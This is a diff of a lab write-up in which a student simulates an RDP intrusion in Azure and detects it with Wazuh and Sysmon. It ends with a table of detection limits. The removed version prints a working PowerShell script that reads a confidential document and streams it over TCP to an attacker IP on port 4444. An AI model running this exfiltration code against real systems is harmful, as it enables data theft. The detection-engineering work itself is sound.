@@ -1,207 +1,114 @@
-# End-to-End RDP Attack Simulation & Detection with Wazuh
+# Week 3 documentation; SOC bootcamp with CCF
 
-A hands-on purple-team lab simulating a full Remote Desktop Protocol (RDP) attack chain in Azure—from brute-force and privilege escalation to PowerShell data exfiltration and log clearing—complete with custom Wazuh correlation rules, Sysmon telemetry, and a real-world brute-force catch.
+For this week, the focus was on simulating an RDP attack and post-exploitation lifecycle, monitoring the Windows endpoint with Wazuh SIEM, engineering custom detection rules, investigating the resulting alerts, and containing malicious bot activity using VirusTotal threat intelligence.
 
----
+For my lab setup, here is the network architecture used for telemetry collection and alert generation:
 
-## Table of Contents
+![Fig 1: Network Architecture Diagram](https://cdn-images-1.medium.com/max/1200/1*el0YalM2hMJtCAh9wI504Q.png)
+*Fig 1: Network Architecture Diagram*
 
-- [Lab Architecture](#lab-architecture)
-- [Environment Setup](#environment-setup)
-- [Custom Wazuh Detection Rules](#custom-wazuh-detection-rules)
-- [Attack Chain Simulation](#attack-chain-simulation)
-  - [1. RDP Logon (Initial Access)](#1-rdp-logon-initial-access)
-  - [2. Privilege Escalation](#2-privilege-escalation)
-  - [3. File Access Discovery](#3-file-access-discovery)
-  - [4. PowerShell Script Block & Network Exfiltration](#4-powershell-script-block--network-exfiltration)
-  - [5. Defense Evasion (Log Clearing)](#5-defense-evasion-log-clearing)
-- [Bonus: Real-World Brute-Force Catch](#bonus-real-world-brute-force-catch)
-- [Mitigation & Remediation](#mitigation--remediation)
-- [Key Takeaways](#key-takeaways)
+I mapped the entire attack scenario out using the MITRE ATT&CK Navigator to visualize the tactics and techniques covered:
 
----
+![Fig 2: MITRE ATT&CK Navigator](https://cdn-images-1.medium.com/max/800/1*ySSMTm-nqHsWbj2u3Mi_oQ.jpeg)
+*Fig 2: MITRE ATT&CK Navigator*
 
-## Lab Architecture
+Here is a breakdown of the selected techniques in the mapping:
 
-- **Cloud Provider:** Microsoft Azure
-- **SIEM / XDR:** Wazuh Manager (deployed on Ubuntu VM — `CCF-Ubuntu`)
-- **Victim Host:** Windows Server VM (`CCF-windows` / agent `Windows_agent`, internal IP `172.16.0.4`)
-- **Telemetry Sources:**
-  - Windows Security Event Logs (Event IDs `4624`, `4625`, `4663`, `1102`, `104`)
-  - PowerShell Operational Logs (Event ID `4104` — Script Block Logging)
-  - Sysmon (Event ID `3` — Network Connection)
-- **Attacker IP (Simulated):** `196.220.136.124`
+![Fig 3: MITRE ATT&CK](https://cdn-images-1.medium.com/max/800/1*OrSZit20GDqnbdMFeUTORg.png)
+*Fig 3: MITRE ATT&CK*
 
-![Lab Architecture Overview](images/fig1.png)
+Having simulated the activity and configured the custom Wazuh rules, it is time to investigate and reconstruct the incident from the logs.
 
----
+It started with an initial failed logon attempt detected against the target host:
 
-## Environment Setup
+![Fig 4a: First failed logon](https://cdn-images-1.medium.com/max/800/1*9JQDmGlAIjbL9wW_lOGczg.png)
+*Fig 4a: First failed logon*
 
-1. Provisioned an Azure Virtual Network containing an Ubuntu VM hosting the **Wazuh Manager** and a Windows VM running the **Wazuh Agent**.
-2. Installed and configured **Sysmon** on the Windows endpoint to capture process creation and outbound network connections.
-3. Enabled **PowerShell Script Block Logging** and **Object Access Auditing** (for sensitive file tracking via Windows Event ID `4663`).
-4. Created local accounts to simulate the attack chain:
-   - `WORKGROUP\Intern` (low-privilege initial access account)
-   - `CCF-windows\Kevin` (IT Manager / elevated account)
-5. Placed a mock sensitive document at:
-   ```text
-   C:\Users\Kevin\Desktop\Corporate\Internal only\Trade secret.docx
-   ```
+![Fig 4b: First failed logon](https://cdn-images-1.medium.com/max/800/1*gUq_JBvkFi7rO70mcA2hkg.png)
+*Fig 4b: First failed logon*
 
-![Azure VMs and Wazuh Agent Connection](images/fig2.png)
+This was followed by a burst of multiple failed logons, pointing to a brute-force attempt:
 
----
+![Fig 5: Multiple failed logon](https://cdn-images-1.medium.com/max/800/1*yTzKMQGq-FaEFIkapcKSqg.png)
+*Fig 5: Multiple failed logon*
 
-## Custom Wazuh Detection Rules
+Eventually, the attacker achieved an initial successful logon:
 
-To chain each stage of the attack together inside Wazuh, custom XML rules were added under `local_rules.xml` targeting Windows Security events, PowerShell Script Block logs, and Sysmon network telemetry.
+![Fig 6a: Initial success](https://cdn-images-1.medium.com/max/800/1*PxCOp5ozPUBs9-3tFYZpvg.png)
+*Fig 6a: Initial success*
 
-![Custom Wazuh Rules Overview](images/fig3.png)
+![Fig 6b: Initial success](https://cdn-images-1.medium.com/max/800/1*PvxW9sPmGo9VEktp3fAtAg.png)
+*Fig 6b: Initial success*
 
-> **Rule Highlights:**
-> - **RDP Logon Rule:** Flags successful RDP logons from external IPs (`WORKGROUP\Intern`).
-> - **Privilege Escalation Rule:** Correlates logon to the IT Manager account (`Kevin`) from a recent brute-force source IP (`196.220.136.124`).
-> - **Rule ID `100105` (PowerShell Exfiltration):** Detects `powershell.exe` initiating an outbound TCP connection via Sysmon Event ID `3`.
->   - **Groups:** `local, windows, rdp_attack_chain, powershell, sysmon`
+From there, I reviewed all actions performed by the initial login session:
 
----
+![Fig 7: All actions by initial login](https://cdn-images-1.medium.com/max/800/1*KOcWbGEZtgwH3rbL-GuAXQ.png)
+*Fig 7: All actions by initial login*
 
-## Attack Chain Simulation
+Next, the attacker pivoted by logging into the `intern` account:
 
-### 1. RDP Logon (Initial Access)
+![Fig 8: Attacker login to intern account](https://cdn-images-1.medium.com/max/800/1*znme6DqR03PQ08D7rKsNKQ.png)
+*Fig 8: Attacker login to intern account*
 
-After simulated brute-force activity, the attacker authenticated via Remote Desktop Connection (RDP) using the low-privilege `Intern` account from `196.220.136.124`.
+Shortly after, privilege escalation activity was observed as special privileges were assigned to the new logon session, triggering custom Wazuh **Rule `100102`**:
 
-- **Wazuh Alert ID:** `1798393220.31986947`
-- **Rule Description:** `User: WORKGROUP\Intern logged using Remote Desktop Connection (RDP) from ip:196.220.136.124.`
-- **Account Name:** `Intern` | **Domain:** `CCF-windows` | **Logon ID:** `0x1A368A`
-- **Security ID (SID):** `S-1-5-21-1955443868-3768461903-3639294691-1000`
+![Fig 9a: Privilege escalation](https://cdn-images-1.medium.com/max/800/1*9i5_pRFGDr_DSqWoJD0jpw.png)
+*Fig 9a: Privilege escalation*
 
-![RDP Logon Alert](images/image_786ddd.png)
+![Fig 9b: Special privilege to new logon](https://cdn-images-1.medium.com/max/800/1*Wry-ueVPfSFca-pCh5SK5g.png)
+*Fig 9b: Special privilege to new logon*
 
----
+![Fig 9c: Rule 100102](https://cdn-images-1.medium.com/max/800/1*xBNHiRCMif3CjCCZQdMvKA.png)
+*Fig 9c: Rule 100102*
 
-### 2. Privilege Escalation
+With elevated access, the attacker accessed sensitive files on the host:
 
-Next, the attacker pivoted into the elevated IT Manager account (`Kevin`). Wazuh correlated the logon with the prior brute-force source IP and flagged Event ID `4624`.
+![Fig 10: File access](https://cdn-images-1.medium.com/max/800/1*W9kKTDff8OgWt8zFQHlMIg.png)
+*Fig 10: File access*
 
-- **Wazuh Alert ID:** `1798393336.32071376`
-- **Rule Description:** `Privilege Escalation: Logon to IT Manager account (Kevin) from recent brute-force IP 196.220.136.124`
-- **Account Name:** `Kevin` | **Domain:** `CCF-windows` | **Logon ID:** `0x2ACACF`
-- **Security ID (SID):** `S-1-5-21-1955443868-3768461903-3639294691-500`
+They then executed commands on the system, firing custom Wazuh **Rule `100105`**:
 
-![Privilege Escalation Alert Header](images/image_786af6.png)
-![Kevin Account Logon Details](images/image_786dd6.png)
+![Fig 11: Command executed](https://cdn-images-1.medium.com/max/800/1*8yFVUcdGgSXR2KDACEKpJA.png)
+*Fig 11: Command executed*
 
-**Assigned Elevated Privileges (`data.win.eventdata.privilegeList`):**
-- `SeSecurityPrivilege`
-- `SeTakeOwnershipPrivilege`
-- `SeLoadDriverPrivilege`
-- `SeBackupPrivilege`
-- `SeRestorePrivilege`
-- `SeDebugPrivilege`
-- `SeSystemEnvironmentPrivilege`
-- `SeImpersonatePrivilege`
-- `SeDelegateSessionUserImpersonatePrivilege`
+![Fig 12: Alert fired for 100105](https://cdn-images-1.medium.com/max/800/1*PY-cmi-EG8EjKApWFOlYWA.png)
+*Fig 12: Alert fired for 100105*
 
-![Assigned Elevated Privileges](images/image_786d9c.png)
+To cover their tracks, the attacker cleared the event logs:
 
----
+![Fig 13: Logs cleared](https://cdn-images-1.medium.com/max/800/1*DMljAjh-mONx_jv3ndOSRg.png)
+*Fig 13: Logs cleared*
 
-### 3. File Access Discovery
+Finally, automated bot activity was observed, checked against VirusTotal to confirm its malicious reputation, and blocked:
 
-With elevated privileges, the attacker used PowerShell to access the target document. Windows Object Access Auditing captured the attempt under **Event ID `4663`**.
+![Fig 14: Bot activity](https://cdn-images-1.medium.com/max/800/1*dCfbj0Pd5092lstrxnU1PA.png)
+*Fig 14: Bot activity*
 
-- **Subject User:** `Kevin` (`Logon ID: 0x2ACACF`)
-- **Process Name:** `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe` (`PID: 0x3340`)
-- **Object Name:** `C:\Users\Kevin\Desktop\Corporate\Internal only\Trade secret.docx`
-- **Access Mask:** `0x1` (ReadData)
+![Fig 15: VirusTotal output](https://cdn-images-1.medium.com/max/800/1*Gg7Vv80UUeIOocNunV99Og.png)
+*Fig 15: VirusTotal output*
 
-![Event ID 4663 File Access](images/image_786aef.png)
+![Fig 16: Block malicious bot](https://cdn-images-1.medium.com/max/800/1*iTF-VGUCB6QgNJb7lQhmnw.png)
+*Fig 16: Block malicious bot*
 
----
+## Timeline reconstruction
 
-### 4. PowerShell Script Block & Network Exfiltration
-
-PowerShell **Script Block Logging** captured the raw exfiltration script reading the file bytes and opening a raw TCP socket to send the data to the attacker's listener on port `4444`:
-
-```powershell
-$attackerIP = "196.220.136.124"
-$port = 4444
-$file = "C:\Users\Kevin\Desktop\Corporate\Internal only\Trade secret.docx"
-$bytes = [System.IO.File]::ReadAllBytes($file)
-$client = New-Object System.Net.Sockets.TCPClient($attackerIP, $port)
-$stream = $client.GetStream()
-$stream.Write($bytes, 0, $bytes.Length)
-```
-
-![PowerShell Script Block Logging](images/image_786ad4.png)
-
-Simultaneously, **Sysmon Event ID `3`** triggered custom Wazuh rule **`100105`**:
-
-- **Wazuh Alert ID:** `1798393502.32214520`
-- **Rule ID:** `100105`
-- **Rule Description:** `PowerShell Exfiltration Suspected: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe (PID: 13120) connected to 196.220.136.124:4444`
-- **Source:** `172.16.0.4:62652` (`CCF-windows`) → **Destination:** `196.220.136.124:4444` (`TCP`)
-
-![Sysmon Exfiltration Alert Rule 100105](images/image_786ab7.png)
-
----
-
-### 5. Defense Evasion (Log Clearing)
-
-To cover their tracks after exfiltrating the file, the attacker cleared both the Windows Security audit log and other Windows event logs. Wazuh captured these immediately under built-in rules **`63103`** and **`63104`**.
-
-| Timestamp | Agent | Rule Description | Rule Level | Rule ID | User |
-| :--- | :--- | :--- | :---: | :---: | :--- |
-| Dec 27, 2026 @ 18:45:49.790 | `Windows_agent` | The audit log was cleared | 5 | `63103` | `Kevin` |
-| Dec 27, 2026 @ 18:45:54.889 | `Windows_agent` | A Windows log file was cleared | 5 | `63104` | `Kevin` |
-| Dec 27, 2026 @ 18:46:27.635 | `Windows_agent` | A Windows log file was cleared | 5 | `63104` | `Kevin` |
-| Dec 27, 2026 @ 18:46:45.192 | `Windows_agent` | A Windows log file was cleared | 5 | `63104` | `Kevin` |
-
-![Windows Event Logs Cleared](images/image_786a9a.png)
-
----
-
-## Bonus: Real-World Brute-Force Catch
-
-Because RDP (TCP port `3389`) was briefly exposed to the internet for the lab, Wazuh also caught **real-world automated brute-force attempts** against the VM.
-
-- **Wazuh Rules Triggered:**
-  - `60122` — *Logon Failure - Unknown user or bad password*
-  - `60104` — *Windows audit failure event*
-- **Source IP:** `39.174.236.152`
-
-![Real-World Brute-Force Alerts](images/image_786a94.png)
-
-### Threat Intelligence Lookup (VirusTotal)
-
-Checking `39.174.236.152` on VirusTotal confirmed it as a known malicious/suspicious source:
-- **Detections:** `2 / 92` security vendors flagged as malicious (`CRDF`: Malicious, `MalwareURL`: Malware; `Gridinsoft` & `SOCRadar`: Suspicious)
-- **CIDR Block:** `39.172.0.0/14`
-- **ASN:** `AS 56041` (*China Mobile Communications corporation*)
-- **Country:** CN
-
-![VirusTotal Reputation for 39.174.236.152](images/image_786a9b.png)
-
----
-
-## Mitigation & Remediation
-
-To block the attacking subnet immediately, an inbound **Azure Network Security Group (NSG)** deny rule was added with higher priority than the default RDP allow rule:
-
-| Priority | Name | Port | Protocol | Source | Destination | Action |
-| :---: | :--- | :---: | :---: | :--- | :---: | :---: |
-| **280** | `Block-malicious-IP` | `3389` | `TCP` | `39.128.0.0/10` | `Any` | **Deny** |
-| 300 | `RDP` | `3389` | `TCP` | `Any` | `Any` | Allow |
-
-![Azure NSG Inbound Port Rule](images/image_786a39.png)
-
----
-
-## Key Takeaways
-
-- **Defense in Depth Works:** Combining Windows Security logs (`4624`, `4663`), PowerShell Script Block Logging (`4104`), and Sysmon network telemetry (`Event ID 3`) makes it nearly impossible for an attacker to exfiltrate data silently.
-- **Centralized Logging Defeats Log Clearing:** Even when `Kevin` cleared the local Windows audit and event logs, Wazuh had already ingested the alerts in real time.
-- **Never Expose RDP Directly:** Exposing port `3389` to `0.0.0.0/0` invites automated global brute-forcing within minutes. Always restrict RDP behind a VPN, Azure Bastion, or strict IP allowlists.
+| Timestamp / Phase | Event Description | Evidence / Rule Triggered | MITRE ATT&CK Tactic / Technique |
+| :--- | :--- | :--- | :--- |
+| **Phase 1: Reconnaissance & Brute Force** | First failed logon attempt detected against the target host, followed by a burst of multiple failed logons. | **Fig 4a, 4b, 5** (First failed logon & multiple failed logon alerts) | Credential Access — Brute Force (T1110) |
+| **Phase 2: Initial Access** | Attacker successfully authenticates after repeated failures; subsequent actions tied to the initial session are logged. | **Fig 6a, 6b, 7** (Initial success & all actions by initial login) | Initial Access — Valid Accounts (T1078) |
+| **Phase 3: Account Pivot** | Attacker logs into the `intern` account. | **Fig 8** (Attacker login to intern account) | Lateral Movement / Persistence — Valid Accounts (T1078) |
+| **Phase 4: Privilege Escalation** | Special privileges assigned to the new logon session, indicating elevated access. | **Fig 9a, 9b, 9c** (Privilege escalation, special privilege to new logon, **Rule 100102**) | Privilege Escalation — Exploitation for Privilege Escalation / Valid Accounts (T1068 / T1078) |
+| **Phase 5: Collection & Execution** | Sensitive file access observed, followed by command execution triggering a custom detection alert. | **Fig 10, 11, 12** (File access, command executed, **Rule 100105**) | Collection (T1005) & Execution — Command and Scripting Interpreter (T1059) |
+| **Phase 6: Defense Evasion** | Windows Event / system logs cleared in an attempt to erase forensic artifacts. | **Fig 13** (Logs cleared) | Defense Evasion — Indicator Removal: Clear Windows Event Logs (T1070.001) |
+| **Phase 7: External Threat & Containment** | Automated bot activity observed, checked against VirusTotal for reputation, and blocked. | **Fig 14, 15, 16** (Bot activity, VirusTotal output, malicious bot blocked) | Command and Control / Impact — Remediation & Blocking |
+
+## Rule limitations
+
+| Rule / Detection Area | Observed Limitation | Operational Impact | Recommended Mitigation |
+| :--- | :--- | :--- | :--- |
+| **Brute-Force Thresholding (Fig 4a–5)** | High volume of failed logons only alerts after threshold/frequency conditions are met; slow-and-low password spraying can slip under the radar. | Delayed detection of credential attacks until multiple failures occur. | Lower alert thresholds for privileged accounts and add long-window correlation rules. |
+| **Valid Account / Logon Correlation (Fig 6a–8)** | Custom rules struggle to distinguish legitimate `intern` logins from compromised sessions without baseline behavioral context. | Increased false positives or missed lateral movement during business hours. | Enforce source-IP allowlisting, MFA, and impossible-travel / off-hours logon correlation. |
+| **Privilege Escalation Detection (`Rule 100102`)** | Relies on specific event IDs (e.g., special privileges assigned to new logon), which trigger frequently for legitimate admin tasks. | Alert fatigue if routine administrative sessions aren't filtered out. | Baseline known admin accounts/hosts and suppress expected service-account noise. |
+| **Command Execution (`Rule 100105`)** | Static keyword/command matching can be bypassed with obfuscation, encoding, or living-off-the-land binaries (LOLBins). | Blind spots against encoded PowerShell or renamed utilities. | Enable Sysmon command-line logging, script block logging, and behavioral detection. |
+| **Log Clearing (Fig 13)** | Detection occurs *after* the logs are wiped, meaning earlier unshipped telemetry may be lost permanently. | Incomplete forensic timeline on the compromised endpoint. | Stream logs in real time to an external SIEM (Wazuh) with write-once/immutable retention. |
+| **Bot / IOC Blocking (Fig 14–16)** | Reactive blocking based on VirusTotal lookups and static IPs doesn't stop attackers rotating through new IPs or proxies. | Temporary containment; attacker can re-engage from fresh infrastructure. | Pair IP blocking with rate limiting, WAF challenges, and automated threat-intel feeds. |
